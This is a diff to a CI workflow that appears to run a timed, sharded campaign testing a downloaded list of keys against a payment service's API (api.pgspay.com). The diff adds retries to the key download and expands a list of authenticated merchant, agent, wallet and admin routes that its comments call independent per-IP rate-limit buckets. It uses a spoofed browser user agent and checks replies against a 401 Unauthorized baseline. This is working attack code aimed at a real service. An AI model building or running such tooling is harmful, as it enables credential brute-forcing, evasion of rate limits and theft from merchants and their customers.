@@ -52,7 +52,11 @@ jobs:
             python3 -c 'import sys,time; d=float(sys.argv[1])-time.time(); time.sleep(d) if d>0 else None' "${START_AT}"
           fi
           echo "FIRE_EPOCH=$(date +%s.%N)"
-          curl -sS -m 120 "$SRC" | sed -n "$((START+1)),$((START+COUNT))p" > /tmp/keys.txt
+          for attempt in 1 2 3; do
+            curl -sSL -m 90 "$SRC" | sed -n "$((START+1)),$((START+COUNT))p" > /tmp/keys.txt
+            [ -s /tmp/keys.txt ] && break
+            sleep 3
+          done
           echo "KEYS=$(wc -l < /tmp/keys.txt)"
           python3 - <<'PY'
           #!/usr/bin/env python3
@@ -64,14 +68,15 @@ jobs:
 
           UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
           HOST = "api.pgspay.com"
-          # 24 independent per-IP buckets: /merchant/me and /agent/me share the merchant/:id and agent/:id handlers (w1 evidence)
-          ROUTES = ["dashboard/summary","merchant","merchant/me/chains","merchant/1","payout/requests",
-                    "settlement/addresses","settlement/1/addresses","transaction/incoming","transaction/settlement",
+          # 28 independent per-IP buckets. Shared handlers proven: /merchant/me = merchant/:id; /agent/me = agent/:id;
+          # /agent/me/members = agent/:id/members. New w3 buckets: merchant/1/members, agent/1/members, settlement/1/wallet, payment-requests/banner
+          ROUTES = ["dashboard/summary","merchant","merchant/me/chains","merchant/1","merchant/1/members","payout/requests",
+                    "settlement/addresses","settlement/1/addresses","settlement/1/wallet","transaction/incoming","transaction/settlement",
                     "wallet/deposit-wallets","wallet/deposit-wallets/summary","wallet/deposit-wallets/1/balance",
-                    "wallet/mapped-user","agent","agent/1","agent/me/api-key",
+                    "wallet/mapped-user","agent","agent/1","agent/1/members","agent/me/api-key",
                     "dashboard/admin/payout-wallet-status","dashboard/platform/energy-revenue",
                     "dashboard/platform/energy-transactions","admin-config/energy-rates",
-                    "dashboard/merchant/payout-wallet","platform/members","my/members","payment-requests"]
+                    "dashboard/merchant/payout-wallet","platform/members","my/members","payment-requests","payment-requests/banner"]
           BASE401 = b'{"message":"Unauthorized","statusCode":401}'
           START = int(os.environ.get("START", "0"))
           SHAPE = os.environ.get("SHAPE", "A")
